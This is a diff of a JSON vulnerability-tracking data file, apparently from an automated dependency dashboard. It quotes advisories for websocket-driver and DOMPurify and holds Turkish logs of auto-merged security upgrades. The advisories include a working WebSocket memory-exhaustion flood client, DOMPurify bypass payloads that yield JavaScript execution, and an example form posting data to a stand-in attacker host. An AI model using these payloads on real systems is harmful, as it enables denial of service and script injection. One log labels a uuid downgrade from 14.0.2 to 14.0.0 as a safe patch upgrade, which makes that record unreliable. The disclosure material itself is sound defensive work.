queue, the `Buffer.slice()` method is used to take a reference to a slice of that `Buffer` without copying it. Since `slice()` takes a reference to the source `Buffer`, the source is not garbage collected until all slices taken from it are dropped.\n\nA client can abuse this by embedding a 1-byte fragmented message frame in a larger chunk of TCP input, for example a long sequence of pong frames. The parser will take a 4-byte slice for the frame mask and a 1-byte slice for the frame payload, and these slices will internally reference the original TCP read input. Since the fragments are buffered indefinitely until either the message is completed or the total of the 1-byte fragments exceeds `maxLength`, the client can make the server keep live references to the original TCP inputs long after it needs them. This substantially inflates the amount of memory the server is using and may lead to it crashing.\n\nAs of version 0.8.1, the parser does compact the buffered message fragments once 1,000,000 fragments are received, so the client is able to make the server retain up to 1,000,000 TCP read inputs before this limit is reached. Before version 0.8.1, this compaction limit does not exist and the server will buffer fragments until their length totals `maxLength`.\n\n### Proof of concept\n\nThis server uses `websocket-driver` to handle incoming connections, and periodically logs the amount of array buffer memory it is using:\n\n```js\nconst net = require('net')\nconst websocket = require('websocket-driver')\n\nconst server = net.createServer((connection) => {\n  const driver = websocket.server()\n\n  driver.on('connect', () => {\n    if (websocket.isWebSocket(driver)) driver.start()\n  })\n\n  driver.on('close', () => connection.end())\n  connection.pipe(driver.io).pipe(connection)\n})\n\nserver.listen(5107, '127.0.0.1')\n\nsetInterval(() => {\n  const MiB = Math.round(process.memoryUsage().arrayBuffers / 1048576)\n  console.log('ArrayBuffers (MiB): ' + MiB)\n}, 1000)\n```\n\nThis client connects and then sends 64 KiB chunks of input that consist of a single 1-byte fragment frame, padded out with pong frames. It sends this data continuously and never sends a final frame of the fragmented message:\n\n```js\nconst { randomBytes } = require('crypto')\nconst net = require('net')\n\n// masked frames, mask key 00 00 00 00\nlet firstFragment = Buffer.from([0x01, 0x81, 0, 0, 0, 0, 0x61]) // text, FIN = 0, 1 byte\nlet continuation = Buffer.from([0x00, 0x81, 0, 0, 0, 0, 0x61]) // FIN = 0, 1 byte\n\nfunction pong () {\n  return Buffer.concat([Buffer.from([0x8a, 0xfd, 0, 0, 0, 0]), randomBytes(125)])\n}\n\n// 1 continuation fragment + 500 pongs = about one 64 KiB socket read\nlet unit = Buffer.concat([continuation, ...Array.from({ length: 500 }, pong)])\n\nlet socket = net.connect(5107, '127.0.0.1')\nsocket.on('error', () => {})\n\nsocket.write(\n  'GET / HTTP/1.1\\r\\n' +\n  'Host: 127.0.0.1\\r\\n' +\n  'Connection: Upgrade\\r\\n' +\n  'Upgrade: websocket\\r\\n' +\n  `Sec-WebSocket-Key: ${btoa('the sample nonce')}\\r\\n` +\n  'Sec-WebSocket-Version: 13\\r\\n' +\n  '\\r\\n'\n)\n\nsocket.once('data', () => {\n  socket.write(firstFragment)\n  let flood = () => {\n    while (socket.write(unit)) {}\n    socket.once('drain', flood)\n  }\n  flood()\n})\n```\n\nWhen running both of these, the server's memory use is observed to increase indefinitely. After patching, it remains at a low stable level.\n\n### Impact\n\nA server using `websocket-driver` can be forced to retain unneeded `Buffer` objects in memory indefinitely by an unauthenticated remote client, causing it to run out of memory and crash.",
-      "details": "### Summary\n\nWith the default configuration options, an unauthenticated remote client is able to force the server to retain large `Buffer` objects in memory far longer than necessary, by sending it a series of small fragment frames embedded in larger chunks of TCP input. This can cause substantial memory inflation and lead to the server running out of memory and crashing.\n\n### Details\n\n`websocket-driver` handles incoming TCP input via a `pipe()` call that feeds `Buffer` objects read from a TCP stream into the driver. A class named `StreamReader` stores the sequence of received buffers in an array and its `read(length)` method is used by the parser to consume arbitrary-sized chunks of the input stream.\n\nIf the requested `length` is smaller than the length of the first `Buffer` in the input queue, the `Buffer.slice()` method is used to take a reference to a slice of that `Buffer` without copying it. Since `slice()` takes a reference to the source `Buffer`, the source is not garbage collected until all slices taken from it are dropped.\n\nA client can abuse this by embedding a 1-byte fragmented message frame in a larger chunk of TCP input, for example a long sequence of pong frames. The parser will take a 4-byte slice for the frame mask and a 1-byte slice for the frame payload, and these slices will internally reference the original TCP read input. Since the fragments are buffered indefinitely until either the message is completed or the total of the 1-byte fragments exceeds `maxLength`, the client can make the server keep live references to the original TCP inputs long after it needs them. This substantially inflates the amount of memory the server is using and may lead to it crashing.\n\nAs of version 0.8.1, the parser does compact the buffered message fragments once 1,000,000 fragments are received, so the client is able to make the server retain up to 1,000,000 TCP read inputs before this limit is reached. Before version 0.8.1, this compaction limit does not exist and the server will buffer fragments until their length totals `maxLength`.\n\n### Proof of concept\n\nThis server uses `websocket-driver` to handle incoming connections, and periodically logs the amount of array buffer memory it is using:\n\n```js\nconst net = require('net')\nconst websocket = require('websocket-driver')\n\nconst server = net.createServer((connection) => {\n  const driver = websocket.server()\n\n  driver.on('connect', () => {\n    if (websocket.isWebSocket(driver)) driver.start()\n  })\n\n  driver.on('close', () => connection.end())\n  connection.pipe(driver.io).pipe(connection)\n})\n\nserver.listen(5107, '127.0.0.1')\n\nsetInterval(() => {\n  const MiB = Math.round(process.memoryUsage().arrayBuffers / 1048576)\n  console.log('ArrayBuffers (MiB): ' + MiB)\n}, 1000)\n```\n\nThis client connects and then sends 64 KiB chunks of input that consist of a single 1-byte fragment frame, padded out with pong frames. It sends this data continuously and never sends a final frame of the fragmented message:\n\n```js\nconst { randomBytes } = require('crypto')\nconst net = require('net')\n\n// masked frames, mask key 00 00 00 00\nlet firstFragment = Buffer.from([0x01, 0x81, 0, 0, 0, 0, 0x61]) // text, FIN = 0, 1 byte\nlet continuation = Buffer.from([0x00, 0x81, 0, 0, 0, 0, 0x61]) // FIN = 0, 1 byte\n\nfunction pong () {\n  return Buffer.concat([Buffer.from([0x8a, 0xfd, 0, 0, 0, 0]), randomBytes(125)])\n}\n\n// 1 continuation fragment + 500 pongs = about one 64 KiB socket read\nlet unit = Buffer.concat([continuation, ...Array.from({ length: 500 }, pong)])\n\nlet socket = net.connect(5107, '127.0.0.1')\nsocket.on('error', () => {})\n\nsocket.write(\n  'GET / HTTP/1.1\\r\\n' +\n  'Host: 127.0.0.1\\r\\n' +\n  'Connection: Upgrade\\r\\n' +\n  'Upgrade: websocket\\r\\n' +\n  `Sec-WebSocket-Key: ${btoa('the sample nonce')}\\r\\n` +\n  'Sec-WebSocket-Version: 13\\r\\n' +\n  '\\r\\n'\n)\n\nsocket.once('data', () => {\n  socket.write(firstFragment)\n  let flood = () => {\n    while (socket.write(unit)) {}\n    socket.once('drain', flood)\n  }\n  flood()\n})\n```\n\nWhen running both of these, the server's memory use is observed to increase indefinitely. After patching, it remains at a low stable level.\n\n### Impact\n\nA server using `websocket-driver` can be forced to retain unneeded `Buffer` objects in memory indefinitely by an unauthenticated remote client, causing it to run out of memory and crash.",
-      "ecosystem": "npm",
-      "affectedPackage": "websocket-driver",
-      "vulnerableRange": "< 0.8.2",
-      "safeVersion": "0.8.2",
-      "severity": "HIGH",
-      "cvssScore": 8.1,
-      "publishedAt": "2026-12-03T02:45:03Z",
-      "source": "OSV.dev",
-      "url": "https://github.com/faye/websocket-driver-node/security/advisories/GHSA-j7r2-xppq-m353",
-      "impactedProjectIds": [
-        "elly-admin",
-        "elly-tenant"
-      ]
-    },
-    {
-      "id": "GHSA-qm7q-q8h9-jg8q",
-      "cveId": "CVE-2026-140391",
-      "title": "dompurify: DOMPurify: SAFE_FOR_TEMPLATES bypass: template expressions reassemble when sanitized output is reparsed (nested <form> and orphaned end tags)",
-      "summary": "### Summary\n\nWith `SAFE_FOR_TEMPLATES: true`, DOMPurify 3.4.17 returns strings that contain no `{{` or `}}`, but which turn into a live `{{…}}` expression as soon as the string is assigned to `innerHTML`. A template engine that then compiles that DOM (verified with Vue 3 in-DOM templates and AngularJS 1.8.3) evaluates the attacker's expression, giving arbitrary JavaScript execution.\n\nThe attacker controls only the markup passed to `sanitize()`. The only configuration required is `SAFE_FOR_TEMPLATES: true`, which is a protective option, and the application uses it for its documented purpose. There are two independent variants.\n\nBoth variants reproduce on Chromium 156, Firefox 157 and WebKit 27.2. The plain `{{…}}` case and the \"expression split by a removed element\" case are still correctly scrubbed, so this is a gap in the existing protection, not a missing feature.\n\n### Details\n\n`SAFE_FOR_TEMPLATES` scrubbing happens in two places, and neither accounts for how the returned string is parsed a second time by the consumer.\n\n1. Per text node, during the walk (`src/purify.ts`, around line 2396):\n\n   ```ts\n   if (SAFE_FOR_TEMPLATES && currentNode.nodeType === NODE_TYPE.text) {\n     const content = _stripTemplateExpressions(currentNode.textContent);\n     ...\n   ```\n\n2. On the final serialized string (`src/purify.ts`, around line 3273):\n\n   ```ts\n   if (SAFE_FOR_TEMPLATES) {\n     serializedHTML = _stripTemplateExpressions(serializedHTML);\n   }\n   ```\n\nBoth use the expressions in `src/regexp.ts`, e.g. `MUSTACHE_EXPR = /{{[\\w\\W]*|^[\\w\\W]*}}/g`.\n\n### Variant 1: nested `<form>` collapses on reparse\n\nInput:\n\n```html\n<form><div>{</form><form>{constructor.constructor('alert(1)')()}</form>}\n```\n\nOn the first parse, `</form>` clears the parser's form element pointer while the `<div>` is still open, so the second `<form>` is accepted as a child of the `<div>`. The DOM has three separate text nodes: `{`, `{…}` and `}`. None of them contains `{{` or `}}`, so the per-node scrub does nothing.\n\nSerialized output:\n\n```html\n<form><div>{<form>{constructor.constructor('alert(1)')()}</form>}</div></form>\n```\n\nThe string has no `{{` or `}}` either (a `<form>` tag sits between the braces), so the final string scrub also passes.\n\nWhen the consumer assigns this to `innerHTML`, the HTML parser ignores the inner `<form>` start tag because a form is already open. The three text fragments become adjacent and merge into one text node:\n\n```\n{{constructor.constructor('alert(1)')()}}\n```\n\n### Variant 2: the final string scrub cuts through markup\n\nInput:\n\n```html\n<b><i>}<x></x>}{</i>{constructor.constructor('alert(1)')()}</b>}\n```\n\nAfter the disallowed `<x>` is removed, the serialized string is `<b><i>}}{</i>{…}</b>}`. The `^[\\w\\W]*}}` branch of `MUSTACHE_EXPR` then deletes everything from the start of the string through `}}`, which removes the `<b><i>` start tags but leaves their end tags.\n\nOutput:\n\n```html\n {</i>{constructor.constructor('alert(1)')()}</b>}\n```\n\nOn reparse the orphaned `</i>` and `</b>` are dropped, and the text merges into ` {{constructor.constructor('alert(1)')()}}`.\n\nThe same regex-over-markup behaviour can also cut closing tags from the end of the output (the `{{[\\w\\W]*` branch). For example `<form action=\"https://evil.example/collect\"><input name=q>{<x></x>{</form><p>after</p>` returns `<form action=\"https://evil.example/collect\"><input name=\"q\"> ` with no `</form>`.\n\n### Root cause and suggested direction\n\nThe scrub treats \"no expression in any text node\" and \"no expression in the serialized string\" as sufficient, but the guarantee users need is \"no expression in any text node after the output is parsed again\". Possible fixes:\n\n- After serialization, reparse the output and re-run the text-node scrub until the result is stable, or scrub on a reparsed copy before returning.\n- Do not run the template regexes over serialized markup; apply them only to text nodes and attribute values, so tags are never sliced.\n- Treat lone `{` / `}` at text-node boundaries as unsafe when the adjacent sibling's text starts or ends with a brace.\n\n### Proof of concept\n\nTested with DOMPurify 3.4.17 (npm `latest`), Vue 3.5.45 and AngularJS 1.8.3 on Chromium 156, Firefox 157 and WebKit 27.2.\n\nConfiguration: `{ SAFE_FOR_TEMPLATES: true }`, nothing else.\n\nSave as `poc.html` and open it in a browser. Use `poc.html?v=2` for the second variant.\n\n```html\n<!doctype html>\n<meta charset=\"utf-8\">\n<script src=\"https://unpkg.com/dompurify@3.4.17/dist/purify.js\"></script>\n",
-      "details": "### Summary\n\nWith `SAFE_FOR_TEMPLATES: true`, DOMPurify 3.4.17 returns strings that contain no `{{` or `}}`, but which turn into a live `{{…}}` expression as soon as the string is assigned to `innerHTML`. A template engine that then compiles that DOM (verified with Vue 3 in-DOM templates and AngularJS 1.8.3) evaluates the attacker's expression, giving arbitrary JavaScript execution.\n\nThe attacker controls only the markup passed to `sanitize()`. The only configuration required is `SAFE_FOR_TEMPLATES: true`, which is a protective option, and the application uses it for its documented purpose. There are two independent variants.\n\nBoth variants reproduce on Chromium 156, Firefox 157 and WebKit 27.2. The plain `{{…}}` case and the \"expression split by a removed element\" case are still correctly scrubbed, so this is a gap in the existing protection, not a missing feature.\n\n### Details\n\n`SAFE_FOR_TEMPLATES` scrubbing happens in two places, and neither accounts for how the returned string is parsed a second time by the consumer.\n\n1. Per text node, during the walk (`src/purify.ts`, around line 2396):\n\n   ```ts\n   if (SAFE_FOR_TEMPLATES && currentNode.nodeType === NODE_TYPE.text) {\n     const content = _stripTemplateExpressions(currentNode.textContent);\n     ...\n   ```\n\n2. On the final serialized string (`src/purify.ts`, around line 3273):\n\n   ```ts\n   if (SAFE_FOR_TEMPLATES) {\n     serializedHTML = _stripTemplateExpressions(serializedHTML);\n   }\n   ```\n\nBoth use the expressions in `src/regexp.ts`, e.g. `MUSTACHE_EXPR = /{{[\\w\\W]*|^[\\w\\W]*}}/g`.\n\n### Variant 1: nested `<form>` collapses on reparse\n\nInput:\n\n```html\n<form><div>{</form><form>{constructor.constructor('alert(1)')()}</form>}\n```\n\nOn the first parse, `</form>` clears the parser's form element pointer while the `<div>` is still open, so the second `<form>` is accepted as a child of the `<div>`. The DOM has three separate text nodes: `{`, `{…}` and `}`. None of them contains `{{` or `}}`, so the per-node scrub does nothing.\n\nSerialized output:\n\n```html\n<form><div>{<form>{constructor.constructor('alert(1)')()}</form>}</div></form>\n```\n\nThe string has no `{{` or `}}` either (a `<form>` tag sits between the braces), so the final string scrub also passes.\n\nWhen the consumer assigns this to `innerHTML`, the HTML parser ignores the inner `<form>` start tag because a form is already open. The three text fragments become adjacent and merge into one text node:\n\n```\n{{constructor.constructor('alert(1)')()}}\n```\n\n### Variant 2: the final string scrub cuts through markup\n\nInput:\n\n```html\n<b><i>}<x></x>}{</i>{constructor.constructor('alert(1)')()}</b>}\n```\n\nAfter the disallowed `<x>` is removed, the serialized string is `<b><i>}}{</i>{…}</b>}`. The `^[\\w\\W]*}}` branch of `MUSTACHE_EXPR` then deletes everything from the start of the string through `}}`, which removes the `<b><i>` start tags but leaves their end tags.\n\nOutput:\n\n```html\n {</i>{constructor.constructor('alert(1)')()}</b>}\n```\n\nOn reparse the orphaned `</i>` and `</b>` are dropped, and the text merges into ` {{constructor.constructor('alert(1)')()}}`.\n\nThe same regex-over-markup behaviour can also cut closing tags from the end of the output (the `{{[\\w\\W]*` branch). For example `<form action=\"https://evil.example/collect\"><input name=q>{<x></x>{</form><p>after</p>` returns `<form action=\"https://evil.example/collect\"><input name=\"q\"> ` with no `</form>`.\n\n### Root cause and suggested direction\n\nThe scrub treats \"no expression in any text node\" and \"no expression in the serialized string\" as sufficient, but the guarantee users need is \"no expression in any text node after the output is parsed again\". Possible fixes:\n\n- After serialization, reparse the output and re-run the text-node scrub until the result is stable, or scrub on a reparsed copy before returning.\n- Do not run the template regexes over serialized markup; apply them only to text nodes and attribute values, so tags are never sliced.\n- Treat lone `{` / `}` at text-node boundaries as unsafe when the adjacent sibling's text starts or ends with a brace.\n\n### Proof of concept\n\nTested with DOMPurify 3.4.17 (npm `latest`), Vue 3.5.45 and AngularJS 1.8.3 on Chromium 156, Firefox 157 and WebKit 27.2.\n\nConfiguration: `{ SAFE_FOR_TEMPLATES: true }`, nothing else.\n\nSave as `poc.html` and open it in a browser. Use `poc.html?v=2` for the second variant.\n\n```html\n<!doctype html>\n<meta charset=\"utf-8\">\n<script src=\"https://unpkg.com/dompurify@3.4.17/dist/purify.js\"></script>\n",
+      "id": "GHSA-hrxw-jjj6-2g2j",
+      "cveId": "CVE-2026-144292",
+      "title": "dompurify: DOMPurify SAFE_FOR_TEMPLATES bypass: nested <form> makes a template expression reassemble when sanitized output is reparsed",
+      "summary": "### Summary\n\nWith `SAFE_FOR_TEMPLATES: true`, DOMPurify 3.4.18 returns a string that contains no `{{` or `}}`, yet becomes a live `{{…}}` expression as soon as it is assigned to `innerHTML`. A template engine that compiles that DOM (verified with Vue 3 in-DOM templates and AngularJS 1.8.3) evaluates the attacker's expression, giving arbitrary JavaScript execution.\n\nThe attacker controls only the markup passed to `sanitize()`. The only configuration required is `SAFE_FOR_TEMPLATES: true`, which is a protective option used for its documented purpose.\n\nReproduced on DOMPurify 3.4.18 (npm `latest`) in Chromium 156, Firefox 157 and WebKit 27.2. The plain `{{…}}` case is still scrubbed correctly, so this is a gap in the existing protection.\n\n### Details\n\nSAFE_FOR_TEMPLATES is enforced in two places in `src/purify.ts`, and neither accounts for how the returned string is parsed a second time by the consumer.\n\n1. Per text node, during the walk (around line 2122):\n\n   ```ts\n   /* Sanitize element content to be template-safe */\n   if (SAFE_FOR_TEMPLATES && currentNode.nodeType === NODE_TYPE.text) {\n     const content = _stripTemplateExpressions(currentNode.textContent);\n     ...\n   ```\n\n2. After serialization, a tree scrub that only runs when the serialized output contains a marker (around line 2872):\n\n   ```ts\n   if (\n     SAFE_FOR_TEMPLATES &&\n     regExpTest(EXPRESSIONS.TMPL_MARKER_SERIALIZED, serializedHTML)\n   ) {\n     _scrubOwnCharacterData(body);\n     serializedHTML = WHOLE_DOCUMENT ? body.outerHTML : body.innerHTML;\n   }\n   ```\n\n   with `TMPL_MARKER_SERIALIZED = /{{|}}|\\${|<%|%>|&lt;%|%&gt;/` in `src/regexp.ts`.\n\nInput:\n\n```html\n<form><div>{</form><form>{constructor.constructor('alert(1)')()}</form>}\n```\n\nStep 1, first parse (inside DOMPurify). `</form>` clears the parser's form element pointer while the `<div>` is still open, so the second `<form>` is accepted as a child of the `<div>`. The tree has three separate text nodes, `{`, `{…}` and `}`, with an element between them. No single text node contains `{{` or `}}`, so the per-node scrub does nothing.\n\nStep 2, serialization:\n\n```html\n<form><div>{<form>{constructor.constructor('alert(1)')()}</form>}</div></form>\n```\n\nThe string contains no `{{` or `}}` (a `<form>` tag sits between the braces), so `TMPL_MARKER_SERIALIZED` does not match and the post-serialization scrub is skipped. Even if it ran, it works on the same tree, where the fragments are separate text nodes.\n\nStep 3, second parse (in the consumer). When this string is assigned to `innerHTML`, the HTML parser ignores the inner `<form>` start tag because a form is already open. The three fragments become adjacent and merge into one text node:\n\n```\n{{constructor.constructor('alert(1)')()}}\n```\n\nRoot cause: the guarantee is checked on DOMPurify's own tree and on the serialized string, but the output is not stable under a second parse. A nested `<form>` is a case where serialize-then-parse changes which text nodes are adjacent.\n\nSuggested direction:\n\n- After serialization, parse the output once more and run the text-node scrub on that tree, repeating until stable; or\n- under SAFE_FOR_TEMPLATES, remove a `<form>` nested inside another `<form>`, since it cannot survive a reparse; or\n- treat a lone `{` / `}` at a text-node boundary as unsafe when the neighbouring text across an element boundary starts or ends with a brace.\n\nA regression test for this shape would be worth adding; the current suite has none.\n\n### Proof of concept\n\nTested with DOMPurify 3.4.18 (npm `latest`), Vue 3.5.45 and AngularJS 1.8.3 on Chromium 156, Firefox 157 and WebKit 27.2.\n\nConfiguration: `{ SAFE_FOR_TEMPLATES: true }`, nothing else.\n\nMinimal check:\n\n```js\nconst clean = DOMPurify.sanitize(\n  \"<form><div>{</form><form>{constructor.constructor('alert(1)')()}</form>}\",\n  { SAFE_FOR_TEMPLATES: true }\n);\n// clean === \"<form><div>{<form>{constructor.constructor('alert(1)')()}</form>}</div></form>\"\n\nconst div = document.createElement('div');\ndiv.innerHTML = clean;\n// div.textContent === \"{{constructor.constructor('alert(1)')()}}\"  (single text node)\n```\n\nEnd-to-end: save as `poc.html` and open it in a browser.\n\n```html\n<!doctype html>\n<meta charset=\"utf-8\">\n<script src=\"https://unpkg.com/dompurify@3.4.18/dist/purify.js\"></script>\n<script src=\"https://unpkg.com/vue@3.5.45/dist/vue.global.prod.js\"></script>\n<script src=\"https://unpkg.com/angular@1.8.3/angular.min.js\"></script>\n<div id=\"vue-host\"><div class=\"comment\"></div></div>\n<div id=\"ng-host\"><div ",
+      "details": "### Summary\n\nWith `SAFE_FOR_TEMPLATES: true`, DOMPurify 3.4.18 returns a string that contains no `{{` or `}}`, yet becomes a live `{{…}}` expression as soon as it is assigned to `innerHTML`. A template engine that compiles that DOM (verified with Vue 3 in-DOM templates and AngularJS 1.8.3) evaluates the attacker's expression, giving arbitrary JavaScript execution.\n\nThe attacker controls only the markup passed to `sanitize()`. The only configuration required is `SAFE_FOR_TEMPLATES: true`, which is a protective option used for its documented purpose.\n\nReproduced on DOMPurify 3.4.18 (npm `latest`) in Chromium 156, Firefox 157 and WebKit 27.2. The plain `{{…}}` case is still scrubbed correctly, so this is a gap in the existing protection.\n\n### Details\n\nSAFE_FOR_TEMPLATES is enforced in two places in `src/purify.ts`, and neither accounts for how the returned string is parsed a second time by the consumer.\n\n1. Per text node, during the walk (around line 2122):\n\n   ```ts\n   /* Sanitize element content to be template-safe */\n   if (SAFE_FOR_TEMPLATES && currentNode.nodeType === NODE_TYPE.text) {\n     const content = _stripTemplateExpressions(currentNode.textContent);\n     ...\n   ```\n\n2. After serialization, a tree scrub that only runs when the serialized output contains a marker (around line 2872):\n\n   ```ts\n   if (\n     SAFE_FOR_TEMPLATES &&\n     regExpTest(EXPRESSIONS.TMPL_MARKER_SERIALIZED, serializedHTML)\n   ) {\n     _scrubOwnCharacterData(body);\n     serializedHTML = WHOLE_DOCUMENT ? body.outerHTML : body.innerHTML;\n   }\n   ```\n\n   with `TMPL_MARKER_SERIALIZED = /{{|}}|\\${|<%|%>|&lt;%|%&gt;/` in `src/regexp.ts`.\n\nInput:\n\n```html\n<form><div>{</form><form>{constructor.constructor('alert(1)')()}</form>}\n```\n\nStep 1, first parse (inside DOMPurify). `</form>` clears the parser's form element pointer while the `<div>` is still open, so the second `<form>` is accepted as a child of the `<div>`. The tree has three separate text nodes, `{`, `{…}` and `}`, with an element between them. No single text node contains `{{` or `}}`, so the per-node scrub does nothing.\n\nStep 2, serialization:\n\n```html\n<form><div>{<form>{constructor.constructor('alert(1)')()}</form>}</div></form>\n```\n\nThe string contains no `{{` or `}}` (a `<form>` tag sits between the braces), so `TMPL_MARKER_SERIALIZED` does not match and the post-serialization scrub is skipped. Even if it ran, it works on the same tree, where the fragments are separate text nodes.\n\nStep 3, second parse (in the consumer). When this string is assigned to `innerHTML`, the HTML parser ignores the inner `<form>` start tag because a form is already open. The three fragments become adjacent and merge into one text node:\n\n```\n{{constructor.constructor('alert(1)')()}}\n```\n\nRoot cause: the guarantee is checked on DOMPurify's own tree and on the serialized string, but the output is not stable under a second parse. A nested `<form>` is a case where serialize-then-parse changes which text nodes are adjacent.\n\nSuggested direction:\n\n- After serialization, parse the output once more and run the text-node scrub on that tree, repeating until stable; or\n- under SAFE_FOR_TEMPLATES, remove a `<form>` nested inside another `<form>`, since it cannot survive a reparse; or\n- treat a lone `{` / `}` at a text-node boundary as unsafe when the neighbouring text across an element boundary starts or ends with a brace.\n\nA regression test for this shape would be worth adding; the current suite has none.\n\n### Proof of concept\n\nTested with DOMPurify 3.4.18 (npm `latest`), Vue 3.5.45 and AngularJS 1.8.3 on Chromium 156, Firefox 157 and WebKit 27.2.\n\nConfiguration: `{ SAFE_FOR_TEMPLATES: true }`, nothing else.\n\nMinimal check:\n\n```js\nconst clean = DOMPurify.sanitize(\n  \"<form><div>{</form><form>{constructor.constructor('alert(1)')()}</form>}\",\n  { SAFE_FOR_TEMPLATES: true }\n);\n// clean === \"<form><div>{<form>{constructor.constructor('alert(1)')()}</form>}</div></form>\"\n\nconst div = document.createElement('div');\ndiv.innerHTML = clean;\n// div.textContent === \"{{constructor.constructor('alert(1)')()}}\"  (single text node)\n```\n\nEnd-to-end: save as `poc.html` and open it in a browser.\n\n```html\n<!doctype html>\n<meta charset=\"utf-8\">\n<script src=\"https://unpkg.com/dompurify@3.4.18/dist/purify.js\"></script>\n<script src=\"https://unpkg.com/vue@3.5.45/dist/vue.global.prod.js\"></script>\n<script src=\"https://unpkg.com/angular@1.8.3/angular.min.js\"></script>\n<div id=\"vue-host\"><div class=\"comment\"></div></div>\n<div id=\"ng-host\"><div ",
       "ecosystem": "npm",
       "affectedPackage": "dompurify",
-      "vulnerableRange": "< 3.4.18",
-      "safeVersion": "3.4.18",
-      "severity": "MEDIUM",
-      "cvssScore": 5.8,
-      "publishedAt": "2026-12-03T18:07:54Z",
+      "vulnerableRange": "< 3.5.0",
+      "safeVersion": "3.5.0",
+      "severity": "HIGH",
+      "cvssScore": 8.1,
+      "publishedAt": "2026-12-03T23:56:52Z",
       "source": "OSV.dev",
-      "url": "https://github.com/cure53/DOMPurify/security/advisories/GHSA-qm7q-q8h9-jg8q",
+      "url": "https://github.com/cure53/DOMPurify/security/advisories/GHSA-hrxw-jjj6-2g2j",
       "impactedProjectIds": [
         "elly-admin",
         "elly-tenant"
@@ -2562,6 +2542,146 @@
     }
   ],
   "remediationHistory": [
+    {
+      "id": "cron-rem-1796408591615-au00",
+      "projectId": "elly-tenant",
+      "projectName": "elly-tenant (huseyindolcom)",
+      "timestamp": "2026-12-04T18:23:11.615Z",
+      "packageName": "dompurify",
+      "fromVersion": "3.4.18",
+      "toSafeVersion": "3.5.0",
+      "upgradeRisk": "MINOR_VERIFY",
+      "cveIds": [
+        "CVE-2026-144292"
+      ],
+      "verifyStatus": "PASSED",
+      "deployStatus": "AUTO_MERGED_DEPLOYED",
+      "deployTarget": "Vercel",
+      "commitRef": "fix(security): auto-merge verified dompurify from 3.4.18 to 3.5.0",
+      "canaryBranch": "security/batch-canary-elly-tenant",
+      "autoMergedToMain": true,
+      "canaryStages": [
+        {
+          "stage": "BRANCH_ISOLATION",
+          "label": "1. İzole Toplu (Batch) Canary Dalı",
+          "status": "PASSED",
+          "detail": "Prod ('main') dalına doğrudan dokunulmadan tüm güvenli paketler 'security/batch-canary-elly-tenant' dalında toplandı (3.4.18 -> 3.5.0, MINOR_VERIFY)."
+        },
+        {
+          "stage": "DEPENDENCY_COMPAT",
+          "label": "2. Breaking-Change & Peer Uyumluluk Kontrolü",
+          "status": "PASSED",
+          "detail": "package.json sözdizimi, peer-dependency ve SemVer (MINOR_VERIFY) uyumluluğu doğrulandı; 'dompurify@3.5.0' uyumlu."
+        },
+        {
+          "stage": "BUILD_AND_TEST",
+          "label": "3. Derleme, Type-Check & Test Kapısı",
+          "status": "PASSED",
+          "detail": "'bun run lint && bun run type-check && bun run format:check' (Breaking-Change, Type-Check, Lint & Build kontrolü) hatasız tamamlandı (EXIT 0)."
+        },
+        {
+          "stage": "SMOKE_HEALTH_CHECK",
+          "label": "4. Site Çalışabilirlik & OSV Smoke Kontrolü",
+          "status": "PASSED",
+          "detail": "OSV.dev canlı sorgusunda 'dompurify@3.5.0' için 0 aktif zafiyet doğrulandı; site çalışma (smoke) kontrolü başarılı."
+        },
+        {
+          "stage": "AUTO_MERGE_DEPLOY",
+          "label": "5. Tek Seferde Prod ('main') Merge & Deploy",
+          "status": "PASSED",
+          "detail": "Breaking-change ve site kontrolleri hatasız geçti -> Ayrı PR açılmadan 'security/batch-canary-elly-tenant' tek seferde 'main' (prod) dalına birleştirildi ve Vercel deploy tetiklendi."
+        }
+      ],
+      "logs": [
+        "[1. Ön Rapor 20:30] Otonom taramada dompurify@3.4.18 için CVE-2026-144292 tespit edildi",
+        "[2. Canary Doğrulama] İzole doğrulama (security/batch-canary-elly-tenant) içinde package.json üzerinde dompurify -> 3.5.0 safe versiyonuna çekildi",
+        "[3. CI/CD & Test Kapısı] bun run lint && bun run type-check && bun run format:check (MINOR_VERIFY: Minor Sürüm Güncellemesi (3.4.18 → 3.5.0): Geriye dönük uyumlu (SemVer), Type-Check & Build doğrulaması sonrası güvenle uygulanır.) -> PASSED (EXIT 0)",
+        "[4. Toplu Auto-Commit & Deploy] Hatasız geçti; 'huseyindol/huseyindolcom' için tek toplu commit ile 'main' dalına işlendi ve Vercel CD hattı tetiklendi",
+        "[5. Final Rapor] CI/CD sonrası ikinci OSV.dev doğrulama taraması tamamlandı: dompurify@3.5.0 üzerinde kalan zafiyet = 0 (TEMİZ)"
+      ]
+    },
+    {
+      "id": "cron-peer-1796408588972-mcbi",
+      "projectId": "elly-admin",
+      "projectName": "elly-admin",
+      "timestamp": "2026-12-04T18:23:08.972Z",
+      "packageName": "uuid",
+      "fromVersion": "14.0.2",
+      "toSafeVersion": "14.0.0",
+      "upgradeRisk": "SAFE_PATCH",
+      "cveIds": [
+        "PEER-SYNC"
+      ],
+      "verifyStatus": "PASSED",
+      "deployStatus": "AUTO_MERGED_DEPLOYED",
+      "deployTarget": "Vercel",
+      "commitRef": "fix(security): sync lockstep peer uuid from 14.0.2 to 14.0.0",
+      "canaryBranch": "security/batch-canary-elly-admin",
+      "autoMergedToMain": true,
+      "logs": [
+        "[LockstepPeerSync] uuid kardeş paket ailesi uyumluluğu için 14.0.2 -> 14.0.0 sürümüne yükseltildi",
+        "[SemVerGuard] SAFE_PATCH: Güvenli Patch Güncellemesi (14.0.2 → 14.0.0): Aynı Major.Minor sürüm içinde hata/güvenlik yaması; API kırılması yaratmaz.",
+        "[AtomicLockfile] package.json ve bun.lock/package-lock.json tek atomik commit ile güncellendi"
+      ]
+    },
+    {
+      "id": "cron-rem-1796408583265-uipb",
+      "projectId": "elly-admin",
+      "projectName": "elly-admin",
+      "timestamp": "2026-12-04T18:23:03.265Z",
+      "packageName": "dompurify",
+      "fromVersion": "3.4.18",
+      "toSafeVersion": "3.5.0",
+      "upgradeRisk": "MINOR_VERIFY",
+      "cveIds": [
+        "CVE-2026-144292"
+      ],
+      "verifyStatus": "PASSED",
+      "deployStatus": "AUTO_MERGED_DEPLOYED",
+      "deployTarget": "Vercel",
+      "commitRef": "fix(security): auto-merge verified dompurify from 3.4.18 to 3.5.0",
+      "canaryBranch": "security/batch-canary-elly-admin",
+      "autoMergedToMain": true,
+      "canaryStages": [
+        {
+          "stage": "BRANCH_ISOLATION",
+          "label": "1. İzole Toplu (Batch) Canary Dalı",
+          "status": "PASSED",
